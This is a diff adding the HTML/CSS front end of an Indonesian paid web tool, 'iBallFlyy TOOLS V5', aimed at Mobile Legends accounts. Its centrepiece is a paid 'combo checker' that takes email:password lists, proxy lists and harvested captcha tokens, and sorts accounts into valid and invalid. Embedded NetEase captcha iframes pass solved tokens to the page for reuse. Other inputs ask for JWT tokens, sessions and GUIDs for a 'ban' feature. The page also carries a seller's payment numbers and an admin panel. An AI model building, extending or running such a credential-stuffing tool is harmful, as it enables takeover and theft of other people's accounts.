+        
+        .log-content {
+            background: rgba(0,0,0,0.3);
+            border-radius: 15px;
+            padding: 12px;
+            max-height: 150px;
+            overflow-y: auto;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 0.7rem;
+            color: #fff;
+        }
+        
+        .log-entry {
+            padding: 3px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.1);
+        }
+        
+        .log-entry.valid { color: #00ff88; }
+        .log-entry.invalid { color: #ff4444; }
+        .log-entry.gagal { color: #ffaa00; }
+        
+        .result-preview {
+            background: rgba(0,0,0,0.3);
+            border-radius: 15px;
+            padding: 12px;
+            margin: 15px 0;
+            max-height: 150px;
+            overflow-y: auto;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 0.7rem;
+        }
+
+        /* Deposit Grid */
+        .deposit-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 10px;
+            margin: 20px 0;
+        }
+        
+        .deposit-card {
+            background: rgba(255,255,255,0.1);
+            border: 2px solid rgba(255,255,255,0.2);
+            border-radius: 25px;
+            padding: 15px;
+            text-align: center;
+            cursor: pointer;
+        }
+        
+        .deposit-card.selected {
+            border-color: #ffaa00;
+            background: rgba(255,170,0,0.2);
+        }
+        
+        .deposit-card .amount {
+            font-size: 1.3rem;
+            font-weight: 800;
+            color: #ffaa00;
+            margin-bottom: 5px;
+        }
+
+        /* Payment Info */
+        .payment-info {
+            background: rgba(255,255,255,0.1);
+            border: 2px solid rgba(255,255,255,0.2);
+            border-radius: 22px;
+            padding: 14px;
+            margin: 18px 0;
+        }
+
+        .payment-item {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 8px 0;
+            color: #fff;
+        }
+
+        .payment-item i {
+            width: 28px;
+            font-size: 1.1rem;
+        }
+
+        /* Copy Button */
+        .copy-button {
+            background: rgba(255,255,255,0.1);
+            border: 2px solid #fff;
+            color: #fff;
+            padding: 12px 20px;
+            border-radius: 30px;
+            font-size: 0.9rem;
+            font-weight: 600;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-top: 15px;
+            width: 100%;
+        }
+
+        .copy-button:hover {
+            background: #fff;
+            color: #0066ff;
+        }
+
+        /* Footer */
+        .footer {
+            text-align: center;
+            padding: 18px;
+            color: rgba(255,255,255,0.5);
+            font-size: 0.75rem;
+        }
+
+        .footer a {
+            color: rgba(255,255,255,0.6);
+            text-decoration: none;
+            margin: 0 6px;
+        }
+
+        .social-links {
+            margin-top: 12px;
+            display: flex;
+            justify-content: center;
+            gap: 16px;
+        }
+
+        .social-links a {
+            width: 38px;
+            height: 38px;
+            background: rgba(255,255,255,0.1);
+            border: 2px solid rgba(255,255,255,0.2);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #fff;
+        }
+
+        /* Limit Banner */
+        .limit-banner {
+            background: rgba(255,170,0,0.2);
+            border: 2px solid #ffaa00;
+            border-radius: 30px;
+            padding: 12px 18px;
+            margin-bottom: 16px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            color: #fff;
+            font-weight: 600;
+        }
+        
+        .limit-banner i {
+            color: #ffaa00;
+            font-size: 1.4rem;
+        }
+        
+        .limit-banner .limit-value {
+            background: #ffaa00;
+            color: #000;
+            padding: 4px 12px;
+            border-radius: 30px;
+            margin-left: auto;
+            font-weight: 800;
+        }
+
+        /* Responsive */
+        @media (max-width: 480px) {
+            .container { padding: 10px; }
+            .header h1 { font-size: 1.6rem; }
+            .menu-grid { gap: 6px; }
+            .menu-card { padding: 8px 2px; }
+            .menu-icon i { font-size: 1.3rem; }
+            .menu-card h3 { font-size: 0.65rem; }
+            .stats-grid { gap: 8px; }
+            .stat-card .stat-value { font-size: 1.4rem; }
+            .captcha-container { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="gradient-bg"></div>
+    
+    <!-- Stars Background -->
+    <div class="stars" id="stars"></div>
+    
+    <!-- Floating Orbs -->
+    <div class="floating-orbs">
+        <div class="orb"></div>
+        <div class="orb"></div>
+        <div class="orb"></div>
+    </div>
+
+    <!-- Loading Screen -->
+    <div class="loading-screen" id="loadingScreen">
+        <div class="loading-content">
+            <div class="loading-logo">iBallFlyy</div>
+            <div class="loading-bar"><div class="loading-progress"></div></div>
+            <div class="loading-text">LOADING TO iBallFlyy TOOLS...</div>
+            <div class="click-to-skip" onclick="skipLoading()">TEKAN UNTUK SKIP</div>
+        </div>
+    </div>
+
+    <!-- Alert -->
+    <div class="alert" id="alert">
+        <i class="fa-solid fa-circle-info"></i>
+        <span id="alertMessage"></span>
+    </div>
+
+    <!-- Login Screen -->
+    <div class="login-screen" id="loginScreen">
+        <div class="login-card">
+            <div class="login-header">
+                <h2 id="loginWebName">iBallFlyy</h2>
+                <p>Login / Register untuk melanjutkan</p>
+            </div>
+            
+            <div class="login-tabs">
+                <div class="login-tab active" onclick="switchLoginTab('login')" id="tabLogin">LOGIN</div>
+                <div class="login-tab" onclick="switchLoginTab('register')" id="tabRegister">REGISTER</div>
+            </div>
+            
+            <div class="login-form active" id="loginForm">
+                <input type="text" id="loginUsername" class="input-field" placeholder="Username">
+                <input type="password" id="loginPassword" class="input-field" placeholder="Password">
+                <button class="login-btn" onclick="handleLogin()" id="loginBtn"><i class="fa-solid fa-right-to-bracket"></i> LOGIN</button>
+            </div>
+            
+            <div class="login-form" id="registerForm">
+                <input type="text" id="registerUsername" class="input-field" placeholder="Username">
+                <input type="password" id="registerPassword" class="input-field" placeholder="Password">
+                <input type="password" id="registerConfirm" class="input-field" placeholder="Konfirmasi Password">
+                <button class="login-btn" onclick="handleRegister()" id="registerBtn"><i class="fa-solid fa-user-plus"></i> REGISTER</button>
+            </div>
+            
+            <div class="login-note">
+                <i class="fa-regular fa-circle-question"></i> Dapatkan saldo dengan deposit
+            </div>
+        </div>
+    </div>
+
+    <!-- Sidebar Toggle -->
+    <div class="sidebar-toggle" id="sidebarToggle" onclick="toggleSidebar()" style="display:none">
+        <i class="fa-solid fa-bars"></i>
+    </div>
+
+    <!-- Sidebar -->
+    <div class="sidebar-overlay" id="sidebarOverlay" onclick="toggleSidebar()"></div>
+    <div class="sidebar" id="sidebar">
+        <div class="sidebar-header">
+            <i class="fa-solid fa-crown"></i>
+            <h3>USER MENU</h3>
+        </div>
+
+        <div class="user-info-sidebar">
+            <div class="user-avatar"><i class="fa-solid fa-user"></i></div>
+            <div class="user-name-sidebar" id="sidebarUsername">Loading...</div>
+            <div class="user-role-sidebar" id="sidebarRole">MEMBER</div>
+            <div class="balance-box">
+                <div class="balance-label"><i class="fa-solid fa-coins"></i> SALDO ANDA</div>
+                <div class="balance-value" id="sidebarBalance">Rp 0</div>
+            </div>
+            <div id="sidebarBadges"></div>
+        </div>
+
+        <ul class="sidebar-menu" id="sidebarMenu">
+            <li><a href="#" onclick="showDepositModal(); return false;"><i class="fa-solid fa-coins"></i> Deposit Saldo</a></li>
+            <li><a href="#" onclick="showHistory(); return false;"><i class="fa-solid fa-clock-rotate-left"></i> History Cek</a></li>
+            <li><a href="#" onclick="showCheckerPage(); return false;"><i class="fa-solid fa-check-double"></i> Cek Combo (Rp20.000)</a></li>
+            <li><a href="#" onclick="showTutorial(); return false;"><i class="fa-solid fa-book-open"></i> Tutorial</a></li>
+            <li><a href="#" onclick="logout(); return false;"><i class="fa-solid fa-sign-out-alt"></i> Logout</a></li>
+        </ul>
+    </div>
+
+    <div class="container" id="mainContainer" style="display:none">
+        <!-- Header -->
+        <div class="header">
+            <div class="logo-wrapper">
+                <h1 id="webTitle">iBallFlyy TOOLS</h1>
+            </div>
+            <p id="webSubtitle">55+ FITUR + CHECKER + ALL MESIN</p>
+            <div class="header-stats">
+                <div class="stat-item"><i class="fa-solid fa-bolt"></i> FAST</div>
+                <div class="stat-item"><i class="fa-solid fa-shield-halved"></i> PRIVASI</div>
+                <div class="stat-item"><i class="fa-solid fa-clock"></i> V5</div>
+            </div>
+        </div>
+
+        <!-- Balance Card -->
+        <div class="balance-card">
+            <div class="balance-info">
+                <div class="label">SALDO ANDA</div>
+                <div class="amount" id="mainBalance">Rp 0</div>
+                <div id="mainBadges"></div>
+            </div>
+            <div class="balance-icon"><i class="fa-solid fa-coins"></i></div>
+        </div>
+
+        <!-- Back Button -->
+        <div class="back-button" id="backButton" onclick="hideCheckerPage()" style="display:none">
+            <i class="fa-solid fa-arrow-left"></i> Kembali ke Menu Utama
+        </div>
+
+        <!-- Menu Grid -->
+        <div class="menu-grid" id="menuGrid"></div>
+
+        <!-- Input Section -->
+        <div class="input-section" id="inputSection">
+            <div class="section-title">
+                <i class="fa-solid fa-sliders"></i>
+                <h2>AKTIFKAN <span class="selected-feature" id="selected-feature">FITUR</span></h2>
+            </div>
+            
+            <div class="price-info-card" id="price-info">
+                <i class="fa-solid fa-coins"></i>
+                <span class="price-text">Pilih fitur untuk melihat harga</span>
+            </div>
+
+            <!-- Standard Input -->
+            <div id="standard-input">
+                <div class="info-card">
+                    <div class="info-icon"><i class="fa-solid fa-circle-info"></i></div>
+                    <div class="info-content">
+                        <p>Format Input: role_id zone_id</p>
+                        <small>Contoh: 105600540 2229</small>
+                    </div>
+                </div>
+
+                <div class="input-group">
+                    <div class="input-label"><i class="fa-solid fa-id-card"></i> Role ID</div>
+                    <div class="input-field"><input type="text" id="role_id" placeholder="Masukkan Role ID" value="105600540"></div>
+                </div>
+
+                <div class="input-group">
+                    <div class="input-label"><i class="fa-solid fa-globe"></i> Zone ID</div>
+                    <div class="input-field"><input type="text" id="zone_id" placeholder="Masukkan Zone ID" value="2229"></div>
+                </div>
+            </div>
+
+            <!-- Ban V2 Input -->
+            <div id="banv2-input" style="display:none">
+                <div class="info-card">
+                    <div class="info-icon"><i class="fa-solid fa-key"></i></div>
+                    <div class="info-content"><p>Masukkan JWT Token, Proxy, dan Token</p></div>
+                </div>
+                <div class="input-field"><input type="text" id="jwt_token" placeholder="JWT Token" value="test"></div>
+                <div class="input-field"><input type="text" id="ban_token" placeholder="Token (Opsional)"></div>
+                <div class="input-field"><input type="text" id="proxy" placeholder="Proxy (user:pass@host:port)"></div>
+            </div>
+
+            <!-- V2L Input -->
+            <div id="v2l-input" style="display:none">
+                <div class="info-card">
+                    <div class="info-icon"><i class="fa-solid fa-shield-halved"></i></div>
+                    <div class="info-content"><p>Masukkan GUID, Session, dan Type</p></div>
+                </div>
+                <div class="input-field"><input type="text" id="guid" placeholder="GUID" value="test"></div>
+                <div class="input-field"><input type="text" id="session" placeholder="Session" value="test"></div>
+                <div class="feature-toggle" style="display:flex;gap:8px">
+                    <div class="tab-btn active" onclick="setV2LType('and')" id="type-and">Android</div>
+                    <div class="tab-btn" onclick="setV2LType('ios')" id="type-ios">iOS</div>
+                </div>
+            </div>
+
+            <!-- Find Input -->
+            <div id="find-input" style="display:none">
+                <div class="info-card">
+                    <div class="info-icon"><i class="fa-solid fa-magnifying-glass"></i></div>
+                    <div class="info-content"><p>Cari akun berdasarkan Nickname</p></div>
+                </div>
+                <div class="input-field"><input type="text" id="find_nickname" placeholder="Nickname" value="Leizensky"></div>
+            </div>
+
+            <button class="btn" onclick="processCheck()" id="process-btn"><i class="fa-solid fa-play"></i> MULAI CEK</button>
+            <button class="tutorial-btn" onclick="showTutorial()"><i class="fa-solid fa-book-open"></i> TUTORIAL KEMBALIKAN AKUN</button>
+
+            <div class="error-message" id="error-message">
+                <i class="fa-solid fa-circle-exclamation"></i>
+                <span id="error-text"></span>
+            </div>
+        </div>
+
+        <!-- Checker Page (MESIN DARI INDEX-1.HTML - TANPA CAPMONSTER) -->
+        <div class="checker-page" id="checkerPage">
+            <div class="input-section">
+                <div class="section-title">
+                    <i class="fa-solid fa-check-double"></i>
+                    <h2>COMBO CHECKER (Rp20.000)</h2>
+                </div>
+
+                <!-- Limit Banner -->
+                <div class="limit-banner">
+                    <i class="fa-solid fa-chart-line"></i>
+                    <span>Maksimal <strong>200</strong> akun per sesi</span>
+                    <span class="limit-value" id="maxAccountsDisplay">200</span>
+                </div>
+
+                <!-- Tabs -->
+                <div class="tab-container">
+                    <div class="tab-btn active" onclick="switchCheckerTab('combo')">Combo</div>
+                    <div class="tab-btn" onclick="switchCheckerTab('proxy')">Proxy</div>
+                    <div class="tab-btn" onclick="switchCheckerTab('captcha')">Captcha</div>
+                </div>
+
+                <!-- Combo Tab -->
+                <div id="checker-tab-combo" class="tab-content active">
+                    <div class="input-label"><i class="fa-solid fa-paste"></i> Paste Combo List</div>
+                    <textarea id="checker-combo-paste" class="input-field" placeholder="email1:password1&#10;email2:password2" rows="5"></textarea>
+
+                    <div class="upload-area" onclick="document.getElementById('checker-combo-file').click()">
+                        <i class="fa-solid fa-cloud-upload-alt"></i>
+                        <p>Upload File Combo</p>
+                        <small>Format .txt</small>
+                    </div>
+                    <input type="file" id="checker-combo-file" accept=".txt" style="display:none" onchange="handleCheckerFile(this, 'combo')">
+                    <div id="checker-combo-info" class="file-info"></div>
+                </div>
+
+                <!-- Proxy Tab -->
+                <div id="checker-tab-proxy" class="tab-content">
+                    <div class="input-label"><i class="fa-solid fa-paste"></i> Paste Proxy List</div>
+                    <textarea id="checker-proxy-paste" class="input-field" placeholder="ip:port&#10;user:pass@ip:port" rows="5"></textarea>
+
+                    <div class="upload-area" onclick="document.getElementById('checker-proxy-file').click()">
+                        <i class="fa-solid fa-cloud-upload-alt"></i>
+                        <p>Upload File Proxy</p>
+                        <small>Format .txt</small>
+                    </div>
+                    <input type="file" id="checker-proxy-file" accept=".txt" style="display:none" onchange="handleCheckerFile(this, 'proxy')">
+                    <div id="checker-proxy-info" class="file-info"></div>
+                </div>
+
+                <!-- Captcha Tab - HANYA MANUAL -->
+                <div id="checker-tab-captcha" class="tab-content">
+                    <div class="input-label"><i class="fa-solid fa-paste"></i> Paste Captcha Tokens</div>
+                    <textarea id="captcha-paste" class="input-field" placeholder="Masukkan token captcha..." rows="3"></textarea>
+
+                    <div class="upload-area" onclick="document.getElementById('checker-captcha-file').click()">
+                        <i class="fa-solid fa-cloud-upload-alt"></i>
+                        <p>Upload File Captcha</p>
+                        <small>Format .txt</small>
+                    </div>
+                    <input type="file" id="checker-captcha-file" accept=".txt" style="display:none" onchange="handleCaptchaFile(this)">
+
+                    <!-- Captcha Farm -->
+                    <div class="captcha-container">
+                        <div class="captcha-box" id="mlbb1">
+                            <iframe srcdoc='
+                                <!DOCTYPE html>
+                                <html>
+                                <head>
+                                    <meta charset="UTF-8">
+                                    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+                                    <script src="https://cstaticdun.126.net/load.min.js"></script>
+                                    <style>
+                                        body { margin: 0; padding: 0; background: transparent; }
+                                        #captcha { width: 100%; height: 100%; }
+                                    </style>
+                                </head>
+                                <body>
+                                    <div id="captcha"></div>
+                                    <script>
+                                        initNECaptcha({
+                                            captchaId: "fef5c67c39074e9d845f4bf579cc07af",
+                                            element: "#captcha",
+                                            mode: "embed",
+                                            width: "100%",
+                                            onVerify: function(err, data) {
+                                                if (!err && data.validate) {
+                                                    window.parent.postMessage({
+                                                        type: "captcha",
+                                                        token: data.validate,
+                                                        id: "mlbb1"
+                                                    }, "*");
+                                                    setTimeout(() => { location.reload(); }, 500);
+                                                }
+                                            }
+                                        });
+                                    </script>
+                                </body>
+                                </html>
+                            '></iframe>
+                        </div>
+                        <div class="captcha-box" id="mlbb2">
+                            <iframe srcdoc='
+                                <!DOCTYPE html>
+                                <html>
+                                <head>
+                                    <meta charset="UTF-8">
+                                    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+                                    <script src="https://cstaticdun.126.net/load.min.js"></script>
+                                    <style>
+                                        body { margin: 0; padding: 0; background: transparent; }
+                                        #captcha { width: 100%; height: 100%; }
+                                    </style>
+                                </head>
+                                <body>
+                                    <div id="captcha"></div>
+                                    <script>
+                                        initNECaptcha({
+                                            captchaId: "fef5c67c39074e9d845f4bf579cc07af",
+                                            element: "#captcha",
+                                            mode: "embed",
+                                            width: "100%",
+                                            onVerify: function(err, data) {
+                                                if (!err && data.validate) {
+                                                    window.parent.postMessage({
+                                                        type: "captcha",
+                                                        token: data.validate,
+                                                        id: "mlbb2"
+                                                    }, "*");
+                                                    setTimeout(() => { location.reload(); }, 500);
+                                                }
+                                            }
+                                        });
+                                    </script>
+                                </body>
+                                </html>
+                            '></iframe>
+                        </div>
+                        <div class="captcha-box" id="mlbb3">
+                            <iframe srcdoc='
+                                <!DOCTYPE html>
+                                <html>
+                                <head>
+                                    <meta charset="UTF-8">
+                                    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+                                    <script src="https://cstaticdun.126.net/load.min.js"></script>
+                                    <style>
+                                        body { margin: 0; padding: 0; background: transparent; }
+                                        #captcha { width: 100%; height: 100%; }
+                                    </style>
+                                </head>
+                                <body>
+                                    <div id="captcha"></div>
+                                    <script>
+                                        initNECaptcha({
+                                            captchaId: "fef5c67c39074e9d845f4bf579cc07af",
+                                            element: "#captcha",
+                                            mode: "embed",
+                                            width: "100%",
+                                            onVerify: function(err, data) {
+                                                if (!err && data.validate) {
+                                                    window.parent.postMessage({
+                                                        type: "captcha",
+                                                        token: data.validate,
+                                                        id: "mlbb3"
+                                                    }, "*");
+                                                    setTimeout(() => { location.reload(); }, 500);
+                                                }
+                                            }
+                                        });
+                                    </script>
+                                </body>
+                                </html>
+                            '></iframe>
+                        </div>
+                    </div>
+
+                    <div class="token-counter">
+                        <i class="fa-solid fa-ticket"></i> Total Tokens: <span id="token-count">0</span>
+                    </div>
+                    <textarea id="captcha-log" class="input-field" readonly placeholder="Token akan muncul di sini..." rows="3"></textarea>
+                </div>
+
+                <!-- Start Button -->
+                <button class="btn" id="checker-start-btn" onclick="startChecker()">
+                    <i class="fa-solid fa-play"></i> MULAI CHECKING (Rp20.000)
+                </button>
+
+                <!-- Stats -->
+                <div class="stats-grid">
+                    <div class="stat-card"><div class="stat-value" id="checker-valid">0</div><div>VALID</div></div>
+                    <div class="stat-card"><div class="stat-value" id="checker-invalid">0</div><div>INVALID</div></div>
+                    <div class="stat-card"><div class="stat-value" id="checker-retry">0</div><div>RETRY</div></div>
+                    <div class="stat-card"><div class="stat-value" id="checker-gagal">0</div><div>GAGAL</div></div>
+                </div>
+
+                <!-- Download Buttons -->
+                <div class="download-buttons">
+                    <button class="download-btn" id="checker-download-valid" onclick="downloadCheckerFile('valid')" disabled>
+                        <i class="fa-solid fa-file-lines"></i> Valid
+                    </button>
+                    <button class="download-btn" id="checker-download-invalid" onclick="downloadCheckerFile('invalid')" disabled>
+                        <i class="fa-solid fa-file-lines"></i> Invalid
+                    </button>
+                </div>
+
+                <!-- Result Preview -->
+                <div class="result-preview" id="checker-preview">Hasil akan tampil di sini...</div>
+
+                <!-- Log -->
+                <div class="log-section">
+                    <div class="log-header" style="display:flex;justify-content:space-between;margin-bottom:8px">
+                        <span><i class="fa-solid fa-terminal"></i> Checking Log</span>
+                        <span>
+                            <i class="fa-regular fa-copy" onclick="copyCheckerLog()" style="cursor:pointer;margin-right:10px"></i>
+                            <i class="fa-regular fa-trash-can" onclick="clearCheckerLog()" style="cursor:pointer"></i>
+                        </span>
+                    </div>
+                    <div class="log-content" id="checker-log"></div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Loading -->
+        <div class="loading" id="loading">
+            <div class="spinner"></div>
+            <p>Memproses...</p>
+        </div>
+
+        <!-- Result Section -->
+        <div class="result-section" id="result-section">
+            <div class="result-header">
+                <h3><i class="fa-solid fa-check-circle"></i> HASIL CEK</h3>
+                <div class="result-badge">SUKSES</div>
+            </div>
+            <div id="result-content"></div>
+            <div class="copy-button" onclick="copyResult()" style="display:none" id="copyResultBtn">
+                <i class="fa-regular fa-copy"></i> SALIN HASIL
+            </div>
+        </div>
+
+        <!-- Footer -->
+        <div class="footer">
+            <p> 2026 iBallFlyy TOOLS V5 - 55+ FITUR + CHECKER</p>
+            <div class="social-links">
+                <a href="https://wa.me/6283152491718" target="_blank"><i class="fa-brands fa-whatsapp"></i></a>
+                <a href="#" target="_blank"><i class="fa-brands fa-telegram"></i></a>
+                <a href="#" target="_blank"><i class="fa-brands fa-tiktok"></i></a>
+            </div>
+        </div>
+    </div>
+
+    <!-- Admin Dashboard Modal -->
+    <div class="modal" id="adminDashboardModal">
+        <div class="modal-content admin-dashboard">
+            <div class="modal-header">
+                <h3><i class="fa-solid fa-chart-line"></i> ADMIN DASHBOARD</h3>
+                <div class="modal-close" onclick="closeModal('adminDashboardModal')"><i class="fa-solid fa-times"></i></div>
+            </div>
+            <div class="modal-body">
+                <div class="admin-stats-grid">
+                    <div class="admin-stat-card">
+                        <div class="admin-stat-icon"><i class="fa-solid fa-users"></i></div>
+                        <div class="admin-stat-value" id="adminTotalUsers">0</div>
+                        <div class="admin-stat-label">TOTAL USER</div>
+                    </div>
+                    <div class="admin-stat-card">
+                        <div class="admin-stat-icon"><i class="fa-solid fa-clock-rotate-left"></i></div>
+                        <div class="admin-stat-value" id="adminTotalUsage">0</div>
+                        <div class="admin-stat-label">TOTAL CEK</div>
+                    </div>
+                    <div class="admin-stat-card">
+                        <div class="admin-stat-icon"><i class="fa-solid fa-toggle-on"></i></div>
+                        <div class="admin-stat-value" id="adminTotalOn">0</div>
+                        <div class="admin-stat-label">FITUR ON</div>
+                    </div>
+                    <div class="admin-stat-card">
+                        <div class="admin-stat-icon"><i class="fa-solid fa-toggle-off"></i></div>
+                        <div class="admin-stat-value" id="adminTotalOff">0</div>
+                        <div class="admin-stat-label">FITUR OFF</div>
+                    </div>
+                </div>
+                
+                <div class="admin-revenue-card">
+                    <div class="admin-revenue-icon"><i class="fa-solid fa-coins"></i></div>
+                    <div class="admin-revenue-value" id="adminTotalRevenue">Rp 0</div>
+                    <div class="admin-revenue-label">TOTAL PENDAPATAN</div>
+                </div>
+
+                <h4 style="color:#fff;margin:15px 0">STATISTIK CHECKER</h4>
+                <div class="admin-stats-grid">
+                    <div class="admin-stat-card">
+                        <div class="admin-stat-value" id="adminTotalChecker">0</div>
+                        <div class="admin-stat-label">TOTAL CEK</div>
+                    </div>
+                    <div class="admin-stat-card">
+                        <div class="admin-stat-value" id="adminTotalValid">0</div>
+                        <div class="admin-stat-label">VALID</div>
+                    </div>
+                    <div class="admin-stat-card">
+                        <div class="admin-stat-value" id="adminTotalInvalid">0</div>
+                        <div class="admin-stat-label">INVALID</div>
+                    </div>
+                    <div class="admin-stat-card">
+                        <div class="admin-stat-value" id="adminTotalGagal">0</div>
+                        <div class="admin-stat-label">GAGAL</div>
+                    </div>
+                </div>
+
+                <h4 style="color:#fff;margin:15px 0">SPAM PROTECTION</h4>
+                <div style="background:rgba(255,255,255,0.1);border:2px solid rgba(255,255,255,0.2);border-radius:20px;padding:15px;margin-bottom:15px">
+                    <div style="display:flex;justify-content:space-between;margin-bottom:10px">
+                        <span>Auto Ban Spam</span>
+                        <span class="status-badge" style="background:#00ff88;color:#000;padding:4px 12px;border-radius:20px">ON</span>
+                    </div>
+                    <div style="display:flex;gap:10px;margin:10px 0">
+                        <input type="number" id="spamLimit" class="input-field" value="5" placeholder="Limit/menit" style="flex:1">
+                        <input type="number" id="spamBanDuration" class="input-field" value="5" placeholder="Blokir (menit)" style="flex:1">
+                    </div>
+                    <button class="btn btn-warning" onclick="saveSpamSettings()" style="padding:12px">SIMPAN SETTINGS</button>
+                    
+                    <div style="display:flex;justify-content:space-between;margin-top:15px;color:#fff">
+                        <span>Total Spam: <span id="totalSpam">0</span></span>
+                        <span>User Banned: <span id="totalBanned">0</span></span>
+                    </div>
+                </div>
+                
+                <h4 style="color:#fff;margin:15px 0">MANAJEMEN USER</h4>
+                <div class="admin-user-list" id="adminUserList" style="max-height:300px;overflow-y:auto"></div>
+                
+                <h4 style="color:#fff;margin:15px 0">KIRIM SALDO</h4>
+                <div style="background:rgba(255,255,255,0.1);border:2px solid rgba(255,255,255,0.2);border-radius:20px;padding:15px">
+                    <input type="text" id="adminTargetUsername" class="input-field" placeholder="Username Tujuan">
+                    <input type="number" id="adminSendAmount" class="input-field" placeholder="Jumlah Saldo" min="1000">
+                    <button class="btn btn-success" onclick="adminSendBalance()">KIRIM</button>
+                </div>
+
+                <h4 style="color:#fff;margin:15px 0">PANEL MENU (EDIT FITUR)</h4>
+                <div style="background:rgba(255,255,255,0.1);border:2px solid rgba(255,255,255,0.2);border-radius:20px;padding:15px">
+                    <input type="text" id="webNameInput" class="input-field" placeholder="Nama Web" value="iBallFlyy">
+                    <div id="adminFeatureList" style="max-height:300px;overflow-y:auto;margin:15px 0"></div>
+                    <button class="btn btn-success" onclick="saveCustomization()">SIMPAN PERUBAHAN</button>
+                </div>
+
+                <h4 style="color:#fff;margin:15px 0">CREATE ADMIN</h4>
+                <div style="background:rgba(255,255,255,0.1);border:2px solid rgba(255,255,255,0.2);border-radius:20px;padding:15px">
+                    <input type="text" id="newAdminUsername" class="input-field" placeholder="Username Admin Baru">
+                    <input type="password" id="newAdminPassword" class="input-field" placeholder="Password">
+                    <button class="btn btn-warning" onclick="createNewAdmin()">JADIKAN ADMIN</button>
+                </div>
+
+                <h4 style="color:#fff;margin:15px 0">UPDATE WEBSITE</h4>
+                <div style="background:rgba(255,255,255,0.1);border:2px solid rgba(255,255,255,0.2);border-radius:20px;padding:15px">
+                    <textarea id="websiteCode" class="input-field" placeholder="Tempel kode HTML website baru..." rows="4"></textarea>
+                    <button class="btn btn-warning" onclick="updateWebsiteWithCode()" style="margin-bottom:10px">UPDATE DENGAN CODE</button>
+                    
+                    <div class="upload-area" onclick="document.getElementById('websiteFile').click()">
+                        <i class="fa-solid fa-cloud-upload-alt"></i>
+                        <p>Atau upload file HTML</p>
+                    </div>
+                    <input type="file" id="websiteFile" accept=".html,.htm" style="display:none" onchange="handleWebsiteFile(this)">
+                    <div id="websiteFileName" class="file-name" style="color:#00ff88;margin-top:10px"></div>
+                    <button class="btn btn-success" onclick="uploadWebsiteFile()" id="uploadWebsiteBtn" disabled style="margin-top:10px">UPLOAD FILE</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Deposit Modal -->
+    <div class="modal" id="depositModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3><i class="fa-solid fa-coins"></i> DEPOSIT SALDO</h3>
+                <div class="modal-close" onclick="closeModal('depositModal')"><i class="fa-solid fa-times"></i></div>
+            </div>
+            <div class="modal-body">
+                <p style="color:#fff;margin-bottom:18px">Pilih nominal deposit</p>
+                
+                <div class="deposit-grid">
+                    <div class="deposit-card" onclick="selectDeposit(5000)"><div class="amount">Rp5.000</div><div>+5.000 Saldo</div></div>
+                    <div class="deposit-card" onclick="selectDeposit(10000)"><div class="amount">Rp10.000</div><div>+10.000 Saldo</div></div>
+                    <div class="deposit-card" onclick="selectDeposit(20000)"><div class="amount">Rp20.000</div><div>+20.000 Saldo</div></div>
+                    <div class="deposit-card" onclick="selectDeposit(50000)"><div class="amount">Rp50.000</div><div>+50.000 Saldo</div></div>
+                    <div class="deposit-card" onclick="selectDeposit(100000)"><div class="amount">Rp100.000</div><div>+100.000 Saldo</div></div>
+                    <div class="deposit-card" onclick="selectDeposit(200000)"><div class="amount">Rp200.000</div><div>+200.000 Saldo</div></div>
+                </div>
+                
+                <div class="payment-info">
+                    <div class="payment-item"><i class="fa-solid fa-money-bill-wave" style="color:#00ff88"></i> DANA: 083152491718 (LESTARI)</div>
+                    <div class="payment-item"><i class="fa-solid fa-money-bill-wave" style="color:#ffaa00"></i> GOPAY: 083152491718 (IBALTAMA)</div>
+                </div>
+                
+                <button class="btn btn-success" onclick="confirmDeposit()" id="depositBtn" disabled>
+                    <i class="fa-brands fa-whatsapp"></i> KONFIRMASI VIA WA
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- History Modal -->
+    <div class="modal" id="historyModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3><i class="fa-solid fa-clock-rotate-left"></i> HISTORY CEK</h3>
+                <div class="modal-close" onclick="closeModal('historyModal')"><i class="fa-solid fa-times"></i></div>
+            </div>
+            <div class="modal-body" id="historyContent"></div>
+        </div>
+    </div>
+
+    <!-- Tutorial Modal -->
+    <div class="modal" id="tutorialModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3><i class="fa-solid fa-book"></i> TUTORIAL KEMBALIKAN AKUN</h3>
+                <div class="modal-close" onclick="closeModal('tutorialModal')"><i class="fa-solid fa-times"></i></div>
+            </div>
+            <div class="modal-body">
+                <div style="background:rgba(255,255,255,0.1);border:2px solid rgba(255,255,255,0.2);border-radius:22px;padding:18px;color:#fff">
+                    <h4 style="color:#ffaa00">TUTORIAL KEMBALIKAN AKUN MLBB HILANG</h4>
+                    <p><span style="color:#ffaa00">1.</span> Buka Customer service => Logo Admin dekat Profil Akun</p>
+                    <p><span style="color:#ffaa00">2.</span> Pilih Pemulihan Akun => Form_Pemulihan akun</p>
+                    <p><span style="color:#ffaa00">3.</span> Masukan ID & Server</p>
+                    <p><span style="color:#ffaa00">4.</span> Pilih Sesuai Keluhan Akun Kalian</p>
+                    <p><span style="color:#ffaa00">5.</span> Masukan Tanggal Kejadian <span style="color:#ff4444">(Jangan isi Tanggal sebelum Topup Terakhir)</span></p>
+                    <p><span style="color:#ffaa00">6.</span> Masukan Bukti Topup Resmi</p>
+                    
+                    <h4 style="color:#ffaa00;margin-top:15px">POINT PENTING</h4>
+                    <div style="background:rgba(255,68,68,0.2);border-left:3px solid #ff4444;padding:10px;border-radius:10px;margin:10px 0">
+                        <p>1. Jika HP anda Di Reset Pabrik Maka dipastikan Gagal Verifikasi</p>
+                        <p>2. Jangan Coba2 Jika Sekiranya Data Belum Yakin Karena Berakibat Limit Device</p>
